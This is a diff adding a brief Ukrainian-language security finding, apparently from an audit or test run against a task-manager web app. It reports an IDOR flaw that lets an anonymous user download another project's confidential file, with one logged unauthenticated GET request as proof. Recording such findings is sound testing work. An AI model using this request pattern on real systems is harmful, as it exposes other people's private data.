@@ -1,0 +1,6 @@
+V-05: IDOR: завантаження чужих файлів
+phase=before  exploited=yes
+доказ: анонім завантажив конфіденційний бюджет проєкту 6
+
+Протокол HTTP:
+  [анонімне завантаження файла id=1] GET http://app:8000/taskManager/download/1/ -> HTTP 200
